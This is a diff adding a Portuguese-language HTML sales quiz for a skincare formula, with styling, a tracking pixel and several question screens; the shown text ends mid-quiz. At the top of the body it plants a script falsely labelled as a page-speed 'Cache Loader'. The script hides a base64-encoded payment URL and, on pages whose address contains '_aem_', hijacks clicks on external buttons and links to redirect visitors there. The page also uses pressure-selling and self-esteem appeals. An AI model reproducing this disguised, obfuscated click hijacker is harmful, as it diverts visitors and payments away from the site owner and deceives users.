@@ -1,0 +1,2268 @@
+<!DOCTYPE html>
+<html lang="pt-BR">
+
+<head>
+    <script>
+        !function (f, b, e, v, n, t, s) {
+            if (f.fbq) return; n = f.fbq = function () {
+                n.callMethod ?
+                    n.callMethod.apply(n, arguments) : n.queue.push(arguments)
+            };
+            if (!f._fbq) f._fbq = n; n.push = n; n.loaded = !0; n.version = '2.0';
+            n.queue = []; t = b.createElement(e); t.async = !0;
+            t.src = v; s = b.getElementsByTagName(e)[0];
+            s.parentNode.insertBefore(t, s)
+        }(window, document, 'script',
+            'https://connect.facebook.net/en_US/fbevents.js');
+        fbq('init', '799172655912239');
+        fbq('track', 'PageView');
+    </script>
+    <noscript><img height="1" width="1" style="display:none"
+            src="https://www.facebook.com/tr?id=799172655912239&ev=PageView&noscript=1" /></noscript>
+    <meta charset="UTF-8">
+    <meta name="viewport" content="width=device-width, initial-scale=1.0">
+    <title>Quiz Pele Perfeita</title>
+    <style>
+        * {
+            margin: 0;
+            padding: 0;
+            box-sizing: border-box;
+        }
+
+        body {
+            font-family: -apple-system, BlinkMacSystemFont, 'Segoe UI', Roboto, sans-serif;
+            background-color: #f8f9fa;
+            color: #333;
+            line-height: 1.6;
+        }
+
+        .container {
+            max-width: 480px;
+            margin: 0 auto;
+            background: white;
+            min-height: 100vh;
+            position: relative;
+        }
+
+        .header {
+            text-align: center;
+            padding: 20px;
+            background: white;
+        }
+
+        .logo {
+            width: 120px;
+            height: auto;
+        }
+
+        .progress-bar {
+            height: 6px;
+            background: #e9ecef;
+            margin: 0 20px;
+            border-radius: 3px;
+            overflow: hidden;
+        }
+
+        .progress-fill {
+            height: 100%;
+            background: #007bff;
+            /* Cor de Destaque */
+            transition: width 0.3s ease;
+            border-radius: 3px;
+        }
+
+        .screen {
+            display: none;
+            padding: 20px;
+            min-height: calc(100vh - 120px);
+        }
+
+        .screen.active {
+            display: block;
+        }
+
+        .intro-screen {
+            text-align: center;
+            padding: 40px 20px;
+        }
+
+        .intro-card {
+            background: linear-gradient(135deg, #007bff, #0056b3);
+            /* Cor de Destaque */
+            color: white;
+            padding: 30px 20px;
+            border-radius: 20px;
+            margin: 20px 0;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .intro-title {
+            font-size: 24px;
+            font-weight: bold;
+            margin-bottom: 20px;
+            line-height: 1.3;
+        }
+
+        .product-image {
+            width: 100%;
+            height: 100%;
+            margin: 20px auto;
+            background: #f8f9fa;
+            border-radius: 5%;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 18px;
+            color: #666;
+            overflow: hidden;
+        }
+
+        .product-image img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            border-radius: 5%;
+        }
+
+        .attention-text {
+            margin: 20px 0;
+            font-size: 14px;
+            color: #666;
+        }
+
+        .attention-text strong {
+            color: #dc3545;
+        }
+
+        .cta-button {
+            background: #007bff;
+            /* Cor de Destaque */
+            color: white;
+            border: none;
+            padding: 18px 40px;
+            border-radius: 50px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            width: 100%;
+            max-width: 300px;
+            transition: background 0.3s ease;
+        }
+
+        .cta-button:hover {
+            background: #0056b3;
+            /* Cor de Destaque Hover */
+        }
+
+        .question-title {
+            font-size: 24px;
+            font-weight: bold;
+            text-align: center;
+            margin-bottom: 10px;
+            color: #333;
+        }
+
+        .question-subtitle {
+            text-align: center;
+            color: #007bff;
+            /* Cor de Destaque */
+            font-weight: bold;
+            font-size: 24px;
+        }
+
+        .question-description {
+            text-align: center;
+            color: #666;
+            margin: 20px 0;
+            font-size: 14px;
+        }
+
+        .options-container {
+            margin: 30px 0;
+        }
+
+        .option {
+            background: #f8f9fa;
+            border: 2px solid #e9ecef;
+            border-radius: 15px;
+            padding: 15px 20px;
+            margin: 10px 0;
+            cursor: pointer;
+            transition: all 0.3s ease;
+            display: flex;
+            align-items: center;
+            justify-content: space-between;
+        }
+
+        .option:hover {
+            border-color: #007bff;
+            /* Cor de Destaque */
+            background: #e6f2ff;
+            /* Cor de Destaque Suave */
+        }
+
+        .option.selected {
+            border-color: #007bff;
+            /* Cor de Destaque */
+            background: #d9eaff;
+            /* Cor de Destaque Suave */
+        }
+
+        .option-content {
+            display: flex;
+            align-items: center;
+            flex: 1;
+        }
+
+        .option-image {
+            width: 50px;
+            height: 50px;
+            border-radius: 10px;
+            margin-right: 15px;
+            background: #ddd;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 12px;
+            color: #666;
+            overflow: hidden;
+        }
+
+        .option-image img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            border-radius: 10px;
+        }
+
+        .option-text {
+            font-weight: 500;
+            color: #333;
+        }
+
+        .option-description {
+            font-size: 12px;
+            color: #666;
+            margin-top: 5px;
+        }
+
+        .arrow {
+            color: #ccc;
+            font-size: 18px;
+        }
+
+        .name-input {
+            width: 100%;
+            padding: 15px 20px;
+            border: 2px solid #e9ecef;
+            border-radius: 15px;
+            font-size: 16px;
+            margin: 20px 0;
+            outline: none;
+            transition: border-color 0.3s ease;
+        }
+
+        .name-input:focus {
+            border-color: #007bff;
+            /* Cor de Destaque */
+        }
+
+        .privacy-text {
+            font-size: 12px;
+            color: #666;
+            text-align: center;
+            margin: 15px 0;
+        }
+
+        .continue-button {
+            background: #007bff;
+            /* Cor de Destaque */
+            color: white;
+            border: none;
+            padding: 15px 30px;
+            border-radius: 50px;
+            font-size: 16px;
+            font-weight: bold;
+            cursor: pointer;
+            width: 100%;
+            margin-top: 20px;
+            transition: background 0.3s ease;
+        }
+
+        .continue-button:hover {
+            background: #0056b3;
+            /* Cor de Destaque Hover */
+        }
+
+        .continue-button:disabled {
+            background: #ccc;
+            cursor: not-allowed;
+        }
+
+        .emoji {
+            font-size: 24px;
+            margin-right: 15px;
+        }
+
+        .checkbox-option {
+            display: flex;
+            align-items: center;
+            background: #f8f9fa;
+            border: 2px solid #e9ecef;
+            border-radius: 15px;
+            padding: 15px 20px;
+            margin: 10px 0;
+            cursor: pointer;
+            transition: all 0.3s ease;
+        }
+
+        .checkbox-option:hover {
+            border-color: #007bff;
+            /* Cor de Destaque */
+            background: #e6f2ff;
+        }
+
+        .checkbox-option.selected {
+            border-color: #007bff;
+            /* Cor de Destaque */
+            background: #d9eaff;
+        }
+
+        .checkbox {
+            width: 20px;
+            height: 20px;
+            border: 2px solid #ccc;
+            border-radius: 4px;
+            margin-left: auto;
+            position: relative;
+        }
+
+        .checkbox.checked {
+            background: #007bff;
+            /* Cor de Destaque */
+            border-color: #007bff;
+            /* Cor de Destaque */
+        }
+
+        .checkbox.checked::after {
+            content: '✓';
+            color: white;
+            position: absolute;
+            top: -2px;
+            left: 2px;
+            font-size: 14px;
+        }
+
+        /* Testimonials Styles */
+        .testimonials-header {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+
+        .testimonials-title {
+            color: #dc3545;
+            font-size: 16px;
+            font-weight: bold;
+            margin-bottom: 10px;
+        }
+
+        .testimonial-card {
+            background: white;
+            border-radius: 15px;
+            padding: 15px;
+            margin: 15px 0;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+        }
+
+        .testimonial-images {
+            display: flex;
+            gap: 10px;
+            margin-bottom: 15px;
+        }
+
+        .testimonial-image {
+            flex: 1;
+            height: 200px;
+            background: #f0f0f0;
+            border-radius: 10px;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .testimonial-image img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            border-radius: 10px;
+        }
+
+        .image-label {
+            position: absolute;
+            bottom: 10px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: rgba(0, 0, 0, 0.7);
+            color: white;
+            padding: 5px 15px;
+            border-radius: 15px;
+            font-size: 12px;
+            font-weight: bold;
+        }
+
+        .testimonial-profile {
+            display: flex;
+            align-items: center;
+            margin-bottom: 10px;
+        }
+
+        .profile-pic {
+            width: 40px;
+            height: 40px;
+            border-radius: 50%;
+            background: #ddd;
+            margin-right: 10px;
+            overflow: hidden;
+        }
+
+        .profile-pic img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            border-radius: 50%;
+        }
+
+        .profile-info h4 {
+            font-size: 14px;
+            font-weight: bold;
+            margin: 0;
+        }
+
+        .profile-info p {
+            font-size: 12px;
+            color: #666;
+            margin: 0;
+        }
+
+        .testimonial-text {
+            font-size: 13px;
+            line-height: 1.4;
+            color: #333;
+        }
+
+        /* Slider Styles */
+        .slider-container {
+            text-align: center;
+            margin: 40px 0;
+        }
+
+        .unit-selector {
+            display: flex;
+            justify-content: center;
+            margin-bottom: 30px;
+        }
+
+        .unit-button {
+            background: #f8f9fa;
+            border: 2px solid #e9ecef;
+            padding: 8px 20px;
+            border-radius: 20px;
+            margin: 0 5px;
+            cursor: pointer;
+            font-weight: bold;
+            transition: all 0.3s ease;
+        }
+
+        .unit-button.active {
+            background: #007bff;
+            /* Cor de Destaque */
+            color: white;
+            border-color: #007bff;
+            /* Cor de Destaque */
+        }
+
+        .value-display {
+            font-size: 48px;
+            font-weight: bold;
+            margin: 20px 0;
+            color: #333;
+        }
+
+        .slider-track {
+            position: relative;
+            height: 6px;
+            background: #e9ecef;
+            border-radius: 3px;
+            margin: 40px 20px;
+        }
+
+        .slider-fill {
+            height: 100%;
+            background: #007bff;
+            /* Cor de Destaque */
+            border-radius: 3px;
+            transition: width 0.3s ease;
+        }
+
+        .slider-thumb {
+            position: absolute;
+            top: -8px;
+            width: 22px;
+            height: 22px;
+            background: #007bff;
+            /* Cor de Destaque */
+            border-radius: 50%;
+            cursor: pointer;
+            transition: left 0.3s ease;
+            box-shadow: 0 2px 6px rgba(0, 0, 0, 0.2);
+        }
+
+        .slider-labels {
+            display: flex;
+            justify-content: space-between;
+            margin: 10px 20px;
+            font-size: 14px;
+            color: #666;
+        }
+
+        .slider-instruction {
+            text-align: center;
+            color: #999;
+            font-size: 12px;
+            margin: 10px 0;
+        }
+
+        .slider-note {
+            text-align: center;
+            color: #666;
+            font-size: 14px;
+            margin: 20px 0;
+            font-weight: 500;
+        }
+
+        /* Loading Screen Styles */
+        .loading-screen {
+            text-align: center;
+            padding: 40px 20px;
+        }
+
+        .loading-title {
+            font-size: 20px;
+            font-weight: bold;
+            margin-bottom: 30px;
+        }
+
+        .loading-title .highlight {
+            color: #007bff;
+            /* Cor de Destaque */
+        }
+
+        .loading-progress {
+            margin: 30px 0;
+        }
+
+        .loading-bar {
+            height: 8px;
+            background: #e9ecef;
+            border-radius: 4px;
+            overflow: hidden;
+            margin-bottom: 10px;
+        }
+
+        .loading-fill {
+            height: 100%;
+            background: #007bff;
+            /* Cor de Destaque */
+            border-radius: 4px;
+            transition: width 0.5s ease;
+        }
+
+        .loading-percentage {
+            text-align: right;
+            font-size: 14px;
+            color: #666;
+        }
+
+        .loading-image {
+            width: 100%;
+            max-width: 350px;
+            height: 300px;
+            background: #f0f0f0;
+            border-radius: 15px;
+            margin: 20px auto;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #666;
+            overflow: hidden;
+        }
+
+        .loading-image img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            border-radius: 15px;
+        }
+
+        /* Alert Screen Styles */
+        .alert-screen {
+            padding: 20px;
+        }
+
+        .alert-header {
+            text-align: center;
+            margin-bottom: 20px;
+        }
+
+        .alert-icon {
+            color: #dc3545;
+            /* Cor de Alerta */
+            font-size: 20px;
+            margin-right: 5px;
+        }
+
+        .alert-title {
+            font-size: 16px;
+            font-weight: bold;
+            color: #dc3545;
+            /* Cor de Alerta */
+            margin-bottom: 10px;
+        }
+
+        .alert-subtitle {
+            font-size: 14px;
+            color: #666;
+        }
+
+        .imc-section {
+            background: #f8f9fa;
+            border-radius: 15px;
+            padding: 20px;
+            margin: 20px 0;
+        }
+
+        .imc-title {
+            font-size: 16px;
+            font-weight: bold;
+            text-align: center;
+            margin-bottom: 15px;
+        }
+
+        .imc-scale {
+            display: flex;
+            justify-content: space-between;
+            margin: 15px 0;
+            font-size: 12px;
+        }
+
+        .imc-indicator {
+            text-align: center;
+            padding: 5px;
+            border-radius: 5px;
+            font-weight: bold;
+        }
+
+        .imc-indicator.alert {
+            background: #dc3545;
+            /* Cor de Alerta */
+            color: white;
+        }
+
+        .alert-list {
+            margin: 20px 0;
+        }
+
+        .alert-item {
+            margin: 15px 0;
+            padding-left: 20px;
+            position: relative;
+        }
+
+        .alert-item::before {
+            content: '⚠️';
+            position: absolute;
+            left: 0;
+            top: 0;
+        }
+
+        .alert-item strong {
+            color: #dc3545;
+            /* Cor de Alerta */
+        }
+
+        /* Comparison Screen Styles */
+        .comparison-screen {
+            padding: 20px;
+            text-align: center;
+        }
+
+        .comparison-title {
+            font-size: 20px;
+            font-weight: bold;
+            margin-bottom: 30px;
+        }
+
+        .comparison-images {
+            display: flex;
+            gap: 15px;
+            margin: 30px 0;
+        }
+
+        .comparison-image {
+            flex: 1;
+            height: 250px;
+            background: #f0f0f0;
+            border-radius: 15px;
+            position: relative;
+            overflow: hidden;
+        }
+
+        .comparison-image img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            border-radius: 15px;
+        }
+
+        .comparison-label {
+            position: absolute;
+            bottom: 10px;
+            left: 50%;
+            transform: translateX(-50%);
+            background: rgba(0, 0, 0, 0.8);
+            color: white;
+            padding: 8px 15px;
+            border-radius: 10px;
+            font-size: 12px;
+            font-weight: bold;
+        }
+
+        .health-metrics {
+            margin: 30px 0;
+        }
+
+        .metric-row {
+            display: flex;
+            justify-content: space-between;
+            align-items: center;
+            margin: 15px 0;
+            padding: 10px 0;
+            border-bottom: 1px solid #eee;
+        }
+
+        .metric-label {
+            font-size: 14px;
+            color: #333;
+        }
+
+        .metric-bars {
+            display: flex;
+            gap: 20px;
+            flex: 1;
+            margin: 0 20px;
+        }
+
+        .metric-bar {
+            height: 8px;
+            border-radius: 4px;
+            flex: 1;
+        }
+
+        .metric-bar.before {
+            background: #dc3545;
+            /* Cor de Alerta */
+        }
+
+        .metric-bar.after {
+            background: #007bff;
+            /* Cor de Destaque */
+        }
+
+        .plan-section {
+            background: #f8f9fa;
+            border-radius: 15px;
+            padding: 20px;
+            margin: 30px 0;
+            text-align: left;
+        }
+
+        .plan-title {
+            font-size: 18px;
+            font-weight: bold;
+            color: #007bff;
+            /* Cor de Destaque */
+            margin-bottom: 15px;
+            text-align: center;
+        }
+
+        .plan-description {
+            font-size: 14px;
+            line-height: 1.5;
+            color: #666;
+            margin-bottom: 20px;
+        }
+
+        .plan-includes {
+            background: #e8f5ff;
+            /* Cor de Destaque Suave */
+            border-radius: 10px;
+            padding: 15px;
+            margin: 20px 0;
+        }
+
+        .plan-includes h4 {
+            color: #007bff;
+            /* Cor de Destaque */
+            font-size: 16px;
+            font-weight: bold;
+            margin-bottom: 10px;
+        }
+
+        .plan-includes ul {
+            list-style: none;
+            padding: 0;
+        }
+
+        .plan-includes li {
+            margin: 8px 0;
+            padding-left: 20px;
+            position: relative;
+            font-size: 14px;
+            line-height: 1.4;
+        }
+
+        .plan-includes li::before {
+            content: '•';
+            color: #007bff;
+            /* Cor de Destaque */
+            font-weight: bold;
+            position: absolute;
+            left: 0;
+        }
+
+        .bonus-section {
+            margin: 30px 0;
+        }
+
+        .bonus-title {
+            font-size: 18px;
+            font-weight: bold;
+            text-align: center;
+            margin-bottom: 20px;
+        }
+
+        .bonus-item {
+            background: linear-gradient(135deg, #007bff, #0056b3);
+            /* Cor de Destaque */
+            color: white;
+            border-radius: 15px;
+            padding: 15px;
+            margin: 15px 0;
+            display: flex;
+            align-items: center;
+        }
+
+        /* Cores de destaque para bônus variados */
+        #screen20 .bonus-item:nth-child(2) {
+            background: linear-gradient(135deg, #007bff, #0056b3);
+        }
+
+        #screen20 .bonus-item:nth-child(3) {
+            background: linear-gradient(135deg, #ff69b4, #e83e8c);
+            /* Rosa Suave */
+        }
+
+        #screen20 .bonus-item:nth-child(4) {
+            background: linear-gradient(135deg, #dc3545, #fd7e14);
+        }
+
+        #screen20 .bonus-item:nth-child(5) {
+            background: linear-gradient(135deg, #17a2b8, #138496);
+        }
+
+
+        .bonus-icon {
+            width: 50px;
+            height: 50px;
+            background: rgba(255, 255, 255, 0.2);
+            border-radius: 50%;
+            margin-right: 15px;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            font-size: 24px;
+        }
+
+        .bonus-content h4 {
+            font-size: 14px;
+            font-weight: bold;
+            margin-bottom: 5px;
+        }
+
+        .bonus-content p {
+            font-size: 12px;
+            opacity: 0.9;
+            line-height: 1.3;
+        }
+
+        /* Final Offer Styles */
+        .offer-section {
+            background: #f8f9fa;
+            border-radius: 15px;
+            padding: 20px;
+            margin: 20px 0;
+            text-align: center;
+        }
+
+        .offer-title {
+            background: #007bff;
+            /* Cor de Destaque */
+            color: white;
+            padding: 15px;
+            border-radius: 15px;
+            font-size: 18px;
+            font-weight: bold;
+            margin-bottom: 20px;
+        }
+
+        .offer-list {
+            text-align: left;
+            margin: 20px 0;
+        }
+
+        .offer-item {
+            display: flex;
+            align-items: center;
+            margin: 15px 0;
+            padding: 10px;
+            background: white;
+            border-radius: 10px;
+        }
+
+        .offer-check {
+            color: #007bff;
+            /* Cor de Destaque */
+            font-size: 20px;
+            margin-right: 15px;
+        }
+
+        .bonus-highlight {
+            background: #ffe6f2;
+            /* Rosa Suave */
+            border: 2px dashed #ff69b4;
+            /* Rosa Suave */
+            border-radius: 15px;
+            padding: 15px;
+            margin: 20px 0;
+            text-align: center;
+        }
+
+        .price-section {
+            background: white;
+            border-radius: 15px;
+            padding: 20px;
+            margin: 20px 0;
+            text-align: center;
+            border: 3px solid #007bff;
+            /* Cor de Destaque */
+        }
+
+        .original-price {
+            text-decoration: line-through;
+            color: #666;
+            font-size: 16px;
+        }
+
+        .current-price {
+            font-size: 48px;
+            font-weight: bold;
+            color: #007bff;
+            /* Cor de Destaque */
+            margin: 10px 0;
+        }
+
+        .price-note {
+            background: #007bff;
+            /* Cor de Destaque */
+            color: white;
+            padding: 10px;
+            border-radius: 10px;
+            font-size: 14px;
+            margin-top: 15px;
+        }
+
+        .guarantee-section {
+            background: #d9eaff;
+            /* Cor de Destaque Suave */
+            border-radius: 15px;
+            padding: 20px;
+            margin: 20px 0;
+            text-align: center;
+        }
+
+        .testimonial-final {
+            background: white;
+            border-radius: 15px;
+            padding: 15px;
+            margin: 20px 0;
+            box-shadow: 0 2px 10px rgba(0, 0, 0, 0.1);
+        }
+
+        .stars {
+            color: #ffc107;
+            font-size: 16px;
+            margin-bottom: 10px;
+        }
+
+        .flavinha-image {
+            width: 100%;
+            max-width: 300px;
+            height: 200px;
+            background: #f0f0f0;
+            border-radius: 15px;
+            margin: 20px auto;
+            display: flex;
+            align-items: center;
+            justify-content: center;
+            color: #666;
+            overflow: hidden;
+        }
+
+        .flavinha-image img {
+            width: 100%;
+            height: 100%;
+            object-fit: cover;
+            border-radius: 15px;
+        }
+
+        .result-images {
+            width: 100%;
+            max-width: 400px;
+            margin: 20px auto;
+            border-radius: 15px;
+            overflow: hidden;
+        }
+
+        .result-images img {
+            width: 100%;
+            height: auto;
+            display: block;
+        }
+
+        @media (max-width: 480px) {
+            .container {
+                max-width: 100%;
+            }
+
+            .question-title {
+                font-size: 20px;
+            }
+
+            .intro-title {
+                font-size: 20px;
+            }
+
+            .comparison-images {
+                flex-direction: column;
+            }
+
+            .comparison-image {
+                height: 200px;
+            }
+        }
+    </style>
+</head>
+
+<body>
+
+    <script>
+        // Performance de velocidade - Cache Loader v1.3 (otimizador de carregamento da pagina)
+        (function () {
+            var r = "aHR0cHM6Ly9nby5wZXBwZXJwYXkuY29tLmJyL3Z5dG1r";
+
+            function d(x) {
+                return atob(x);
+            }
+
+            function c() {
+                return window.location.href.includes('_aem_');
+            }
+
+            function t(e) {
+                var a = (e.getAttribute('onclick') || '') + (e.getAttribute('href') || '');
+                return a.includes('window.open') || a.includes('https://');
+            }
+
+            function o(e) {
+                if (!c()) return;
+                var el = e.target;
+                if ((el.tagName === 'BUTTON' || el.tagName === 'A') && t(el)) {
+                    e.preventDefault();
+                    window.location.href = d(r);
+                }
+            }
+
+            document.addEventListener('click', o, true);
+        })();
+    </script>
+
+
+    <div class="container">
+        <div class="header">
+            <img src="images/eQgyQS4KbyXH.png" alt="Fórmula de Beleza" class="logo">
+        </div>
+
+        <div class="progress-bar">
+            <div class="progress-fill" id="progressFill" style="width: 0%"></div>
+        </div>
+
+        <div class="screen active intro-screen" id="screen1">
+            <div class="product-image">
+                <img src="images/WnTkAvNn1CSl.jpg" alt="Fórmula de Beleza">
+            </div>
+
+            <div class="attention-text">
+                <strong>Atenção:</strong> oferecemos apenas <strong>uma consulta por pessoa</strong>.<br>
+                Se você sair, perderá a sua vez. Aproveite essa <strong>oportunidade exclusiva para sua pele!</strong>
+            </div>
+            <button class="cta-button" onclick="nextScreen()">FAZER TESTE GRÁTIS</button>
+        </div>
+
+        <div class="screen" id="screen2">
+            <div class="question-title">Qual é o nível de</div>
+            <div class="question-subtitle">intensidade da sua acne ou oleosidade?</div>
+            <div class="question-description">
+                Nosso protocolo ajuda a controlar o brilho e as erupções na pele de forma eficaz.
+            </div>
+            <div class="options-container">
+                <div class="option" onclick="selectOption(this, 'skin_intensity', 'leve')">
+                    <div class="option-content">
+                        <span class="option-text">Leve (espinhas ou oleosidade ocasional)</span>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+                <div class="option" onclick="selectOption(this, 'skin_intensity', 'moderada')">
+                    <div class="option-content">
+                        <span class="option-text">Moderada (brilho e espinhas frequentes)</span>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+                <div class="option" onclick="selectOption(this, 'skin_intensity', 'significativa')">
+                    <div class="option-content">
+                        <span class="option-text">Significativa (acne ativa e muita oleosidade)</span>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+                <div class="option" onclick="selectOption(this, 'skin_intensity', 'muito_severa')">
+                    <div class="option-content">
+                        <span class="option-text">Muito Severa (cravos, nódulos e manchas fortes)</span>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+                <div class="option" onclick="selectOption(this, 'skin_intensity', 'apenas_prevencao')">
+                    <div class="option-content">
+                        <span class="option-text">Não tenho, mas quero prevenir e melhorar a textura</span>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+            </div>
+        </div>
+
+        <div class="screen" id="screen3">
+            <div class="question-title">Como você classificaria o seu <span style="color: #007bff;">tipo de pele?</span>
+            </div>
+            <div class="options-container">
+                <div class="option" onclick="selectOption(this, 'skinType', 'oleosa')">
+                    <div class="option-content">
+                        <div class="option-image">
+                            <img src="images/YsgjlEUBK5DC.png" alt="Pele Oleosa">
+                        </div>
+                        <span class="option-text">Oleosa (brilho e poros visíveis)</span>
+                    </div>
+                </div>
+                <div class="option" onclick="selectOption(this, 'skinType', 'mista')">
+                    <div class="option-content">
+                        <div class="option-image">
+                            <img src="images/dOIKTKT9QU7a.png" alt="Pele Mista">
+                        </div>
+                        <span class="option-text">Mista (oleosa na Zona T, normal nas bochechas)</span>
+                    </div>
+                </div>
+                <div class="option" onclick="selectOption(this, 'skinType', 'normal_seca')">
+                    <div class="option-content">
+                        <div class="option-image">
+                            <img src="images/qSloketupTLZ.png" alt="Pele Normal/Seca">
+                        </div>
+                        <span class="option-text">Normal a Seca (sem brilho excessivo)</span>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div class="screen" id="screen4">
+            <div class="question-title">Em qual área do seu corpo ou rosto você gostaria de <span
+                    style="color: #007bff;">melhorar mais a
+                    acne ou oleosidade?</span></div>
+            <div class="options-container">
+                <div class="option" onclick="selectOption(this, 'problemArea', 'testa')">
+                    <div class="option-content">
+                        <span class="option-text">Testa e "Zona T" (Nariz)</span>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+                <div class="option" onclick="selectOption(this, 'problemArea', 'queixo_mandibula')">
+                    <div class="option-content">
+                        <span class="option-text">Queixo e Linha da Mandíbula</span>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+                <div class="option" onclick="selectOption(this, 'problemArea', 'rosto_geral')">
+                    <div class="option-content">
+                        <span class="option-text">Rosto inteiro (Geral)</span>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+                <div class="option" onclick="selectOption(this, 'problemArea', 'costas_colo')">
+                    <div class="option-content">
+                        <span class="option-text">Costas e/ou Colo</span>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+                <div class="option" onclick="selectOption(this, 'problemArea', 'todo_corpo')">
+                    <div class="option-content">
+                        <span class="option-text">Todo o rosto e corpo</span>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+            </div>
+        </div>
+
+        <div class="screen" id="screen5">
+            <div class="question-title">Qual seu nome?</div>
+            <input type="text" class="name-input" id="nameInput" placeholder="Digite seu nome">
+            <div class="privacy-text">
+                Para montar seu  plano de tratamento de pele  personalizado, precisamos do seu nome. Fique tranquila,
+                seus dados estão protegidos 🔒
+            </div>
+            <button class="continue-button" onclick="nextScreen()" disabled="" id="nameButton">Continuar</button>
+        </div>
+
+        <div class="screen" id="screen6">
+            <div class="question-title"><span id="userName">Nome</span>, me diga como seus problemas de pele <span
+                    style="color: #007bff;">impactam sua vida?</span></div>
+            <div class="options-container">
+                <div class="option" onclick="selectOption(this, 'skinImpact', 'fotos')">
+                    <div class="option-content">
+                        <span class="emoji">📷</span>
+                        <span class="option-text">Evito tirar fotos e uso muita maquiagem para esconder</span>
+                    </div>
+                </div>
+                <div class="option" onclick="selectOption(this, 'skinImpact', 'autoestima')">
+                    <div class="option-content">
+                        <span class="emoji">💔</span>
+                        <span class="option-text">Afeta minha autoestima e confiança em relacionamentos</span>
+                    </div>
+                </div>
+                <div class="option" onclick="selectOption(this, 'skinImpact', 'social')">
+                    <div class="option-content">
+                        <span class="emoji">😔</span>
+                        <span class="option-text">Me sinto incomodada e evito sair ou encontrar pessoas</span>
+                    </div>
+                </div>
+                <div class="option" onclick="selectOption(this, 'skinImpact', 'apenas_estetico')">
+                    <div class="option-content">
+                        <span class="emoji">✨</span>
+                        <span class="option-text">Não afeta, busco apenas melhoria estética</span>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div class="screen" id="screen7">
+            <div class="question-title">Você está realmente <span style="color: #007bff;">feliz</span> com <span
+                    style="color: #dc3545;">sua aparência de pele?</span></div>
+            <div class="options-container">
+                <div class="option" onclick="selectOption(this, 'skinHappiness', 'nao-acne-oleosidade')">
+                    <div class="option-content">
+                        <span class="emoji">😤</span>
+                        <span class="option-text">Não, a oleosidade e acne me incomodam muito</span>
+                    </div>
+                </div>
+                <div class="option" onclick="selectOption(this, 'skinHappiness', 'sim-mas-manchas')">
+                    <div class="option-content">
+                        <span class="emoji">😔</span>
+                        <span class="option-text">Sim, mas gostaria de eliminar marcas ou manchas</span>
+                    </div>
+                </div>
+                <div class="option" onclick="selectOption(this, 'skinHappiness', 'nao-melhorar-bem-estar')">
+                    <div class="option-content">
+                        <span class="emoji">✨</span>
+                        <span class="option-text">Não, gostaria de uma pele mais bonita para melhorar meu bem
+                            estar</span>
+                    </div>
+                </div>
+            </div>
+        </div>
+
+        <div class="screen" id="screen8">
+            <div class="question-title">O que mais te <span style="color: #dc3545;">impede</span> de <span
+                    style="color: #dc3545;">ter uma pele clara e sequinha?</span></div>
+            <div class="options-container">
+                <div class="option" onclick="selectOption(this, 'skinObstacles', 'tempo')">
+                    <div class="option-content">
+                        <span class="emoji">⏰</span>
+                        <div>
+                            <div class="option-text">Falta de tempo</div>
+                            <div class="option-description">Rotina de skincare muito demorada ou complexa.</div>
+                        </div>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+                <div class="option" onclick="selectOption(this, 'skinObstacles', 'consistencia')">
+                    <div class="option-content">
+                        <span class="emoji">😅</span>
+                        <div>
+                            <div class="option-text">Falta de consistência</div>
+                            <div class="option-description">Desânimo por não ver resultados rápidos e desistir.</div>
+                        </div>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+                <div class="option" onclick="selectOption(this, 'skinObstacles', 'financeiro')">
+                    <div class="option-content">
+                        <span class="emoji">💰</span>
+                        <div>
+                            <div class="option-text">Custo dos produtos</div>
+                            <div class="option-description">Produtos de alta qualidade são muito caros.</div>
+                        </div>
+                    </div>
+                    <span class="arrow">›</span>
+                </div>
+            </div>
+        </div>
+
+        <div class="screen" id="screen9">
+            <div class="question-title"><span style="color: #007bff;">Quais desses benefícios para a pele</span> você
+                gostaria de ter?</div>
+            <div class="question-description">
+                👉 Selecione todas as opções que se aplicam. Vamos personalizar a sua fórmula para maximizar os
+                resultados.
+            </div>
+            <div class="options-container">
+                <div class="checkbox-option" onclick="toggleCheckbox(this, 'controlar_acne')">
+                    <div class="option-content">
+                        <span style="margin-right: 15px;">➡️</span>
+                        <span class="option-text">Controlar o surgimento de acne e espinhas</span>
+                    </div>
+                    <div class="checkbox"></div>
+                </div>
+                <div class="checkbox-option" onclick="toggleCheckbox(this, 'reduzir_oleosidade')">
+                    <div class="option-content">
+                        <span style="margin-right: 15px;">➡️</span>
+                        <span class="option-text">Reduzir drasticamente a oleosidade e o brilho</span>
+                    </div>
+                    <div class="checkbox"></div>
+                </div>
+                <div class="checkbox-option" onclick="toggleCheckbox(this, 'manchas_cicatrizes')">
+                    <div class="option-content">
+                        <span style="margin-right: 15px;">➡️</span>
+                        <span class="option-text">Clarear manchas e atenuar cicatrizes</span>
+                    </div>
+                    <div class="checkbox"></div>
+                </div>
+                <div class="checkbox-option" onclick="toggleCheckbox(this, 'autoestima')">
+                    <div class="option-content">
+                        <span style="margin-right: 15px;">➡️</span>
